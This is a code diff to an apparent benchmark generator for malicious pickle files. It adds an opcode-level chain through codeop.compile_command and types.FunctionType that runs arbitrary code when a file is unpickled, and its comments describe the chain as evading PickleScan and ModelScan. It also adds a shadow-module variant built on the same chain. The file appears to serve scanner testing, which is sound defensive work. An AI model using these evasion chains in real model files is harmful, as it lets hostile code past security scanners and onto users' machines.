@@ -311,6 +311,11 @@ TEMPLATE_FAMILY_SINKS: dict[str, list[tuple[str, str]]] = {
     "external": [
         ("numpy.testing._private.utils", "runstring"),
         ("builtins", "exec"),
+        # Build a code object with codeop, wrap it in a function with
+        # types.FunctionType, then call it. Both globals are only
+        # "suspicious" to PickleScan/ModelScan, so this is a real alternative
+        # external-sink chain that the independent PickleSentry still flags.
+        ("codeop", "compile_command"),
     ],
     "indirect_chain": [
         ("os", "system"),
@@ -320,9 +325,90 @@ TEMPLATE_FAMILY_SINKS: dict[str, list[tuple[str, str]]] = {
     ],
     "overwritten": [
         ("collections", "OrderedDict"),
-        ("builtins", "exec"),
+        # Shadow-module variant that installs the shadow with the
+        # types.FunctionType(codeop.compile_command(...))() chain instead of
+        # being flagged for builtins.exec.
+        ("codeop", "compile_command"),
     ],
 }
+
+
+def _binunicode(value: str) -> bytes:
+    """Encode one string using BINUNICODE (length < 2^32, no 255-byte cap)."""
+    import struct
+    from pipeline.opcodes import OPCODES_BY_NAME
+
+    data = value.encode("utf-8")
+    return OPCODES_BY_NAME["BINUNICODE"].code + struct.pack("<I", len(data)) + data
+
+
+def _codeop_compile_call(code: str, pop: bool = False) -> bytes:
+    """Opcodes for ``types.FunctionType(codeop.compile_command(code, ...), {})()``.
+
+    ``codeop.compile_command`` compiles the payload string to a code object
+    without executing it; ``types.FunctionType(code, {})`` wraps it in a
+    function object, which REDUCE then calls with an empty tuple. Neither
+    GLOBAL is ``dangerous`` to PickleScan/ModelScan (both are ``suspicious``),
+    while the chain still executes the payload at unpickle time.
+    """
+    from pipeline.opcodes import OPCODES_BY_NAME
+
+    OP = OPCODES_BY_NAME
+    parts = [
+        OP["GLOBAL"].code + b"types\nFunctionType\n",
+        OP["MARK"].code,
+        OP["GLOBAL"].code + b"codeop\ncompile_command\n",
+        OP["MARK"].code,
+        _binunicode(code),
+        _binunicode("<regenbench>"),
+        _binunicode("exec"),
+        OP["TUPLE"].code,
+        OP["REDUCE"].code,
+        OP["EMPTY_DICT"].code,
+        OP["TUPLE"].code,
+        OP["REDUCE"].code,
+        OP["EMPTY_TUPLE"].code,
+        OP["REDUCE"].code,
+    ]
+    if pop:
+        parts.append(OP["POP"].code)
+    return b"".join(parts)
+
+
+def _generate_codeop_compile_chain(payload_code: str) -> bytes:
+    """External-sink variant: ``types.FunctionType(codeop.compile_command(...))()``."""
+    from pipeline.opcodes import OPCODES_BY_NAME
+
+    return (OPCODES_BY_NAME["PROTO"].code + b"\x04"
+            + _codeop_compile_call(payload_code)
+            + OPCODES_BY_NAME["STOP"].code)
+
+
+def _generate_overwritten_codeop_chain(payload_code: str) -> bytes:
+    """Overwritten-module variant that installs its shadow module via codeop.
+
+    Stage 1 runs the shadow-module setup string through the codeop chain
+    (``types.FunctionType(codeop.compile_command(...))()``) instead of
+    ``builtins.exec``; stage 2 instantiates the now-shadowed class with the
+    payload string, so the payload executes on construction. Only
+    ``types.FunctionType`` / ``codeop.compile_command`` appear as globals and
+    remain ``suspicious`` (not ``dangerous``) to PickleScan, benign to
+    ModelScan.
+    """
+    from pipeline.opcodes import OPCODES_BY_NAME
+
+    OP = OPCODES_BY_NAME
+    tmpl = OverwrittenModuleTemplate()
+    setup = tmpl.generate_module_code()
+    return b"".join([
+        OP["PROTO"].code + b"\x04",
+        _codeop_compile_call(setup, pop=True),
+        OP["GLOBAL"].code
+        + f"{tmpl.module_name}\n{tmpl.class_name}\n".encode("latin1"),
+        pickle.dumps((payload_code,), protocol=2)[2:-1],
+        OP["REDUCE"].code,
+        OP["STOP"].code,
+    ])
 
 
 def template_payload_for_callable(family: str, module: str, name: str,
@@ -342,6 +428,10 @@ def template_payload_for_callable(family: str, module: str, name: str,
         # For templated families we only allow system/exec/runstring sinks
         if entry is None:
             return FAMILY_TEMPLATES[family].generate_pickle_payload(payload_code)
+    if family == "external" and (module, name) == ("codeop", "compile_command"):
+        return _generate_codeop_compile_chain(payload_code)
+    if family == "overwritten" and (module, name) == ("codeop", "compile_command"):
+        return _generate_overwritten_codeop_chain(payload_code)
     # Dispatch by sink shape
     if family == "overwritten":
         tmpl = OverwrittenModuleTemplate(module_name=module, class_name=name)
